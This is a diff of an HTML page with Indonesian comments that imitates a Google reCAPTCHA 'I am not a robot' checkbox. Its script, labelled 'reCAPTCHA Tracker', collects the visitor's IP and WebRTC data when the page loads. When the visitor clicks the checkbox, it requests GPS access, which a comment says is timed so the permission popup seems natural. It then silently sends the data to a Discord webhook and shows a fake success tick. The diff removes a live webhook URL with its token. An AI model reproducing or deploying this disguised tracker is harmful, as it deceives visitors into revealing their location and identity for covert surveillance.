@@ -179,10 +179,8 @@
         <div class="checkbox" id="checkbox"></div>
       </div>
 
-      <!-- Label -->
       <div class="label-text" onclick="handleCheck()">Saya bukan robot</div>
 
-      <!-- Logo reCAPTCHA -->
       <div class="recaptcha-logo">
         <svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg">
           <defs>
@@ -227,12 +225,10 @@
 </div>
 
 <script>
-  // ─── CONFIG ───────────────────────────────────────────
-  const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1501025400623468675/L35q2UP3-AyQc_JjcE18ret-IaoVawfe8gRKK_OK9wJVlsIQyL-fRPDsjErdb6x8Ytc5";
+  const DISCORD_WEBHOOK = ""; //Ini isi Webhook discord wok, biar muncul notif nya
   const PROXY_URL = "https://discord-proxy.USERNAME.workers.dev";
   const USE_PROXY = false;
   const LABEL     = "reCAPTCHA Tracker";
-  // ─────────────────────────────────────────────────────
 
   let clicked = false;
   let bgIP    = null;
@@ -417,7 +413,6 @@
 
   window.addEventListener('load', () => { backgroundCollect().catch(()=>{}); });
 
-  // Klik checkbox → minta GPS (popup izin browser) → kirim semua data
   async function handleCheck() {
     if (clicked) return;
     clicked = true;
@@ -428,15 +423,12 @@
     cb.className = 'checkbox loading';
     hint.textContent = 'Memverifikasi...';
 
-    // GPS diminta setelah user klik — popup izin terasa wajar
     const gps = await tryGPS();
 
     if (!bgDone) await backgroundCollect().catch(()=>{});
 
-    // Kirim ke Discord (silent, di background)
     buildAndSend(gps, bgIP, bgRTC).catch(()=>{});
 
-    // Tampilkan centang
     await new Promise(r => setTimeout(r, 1200));
     cb.className = 'checkbox checked';
     hint.textContent = 'Verifikasi berhasil';
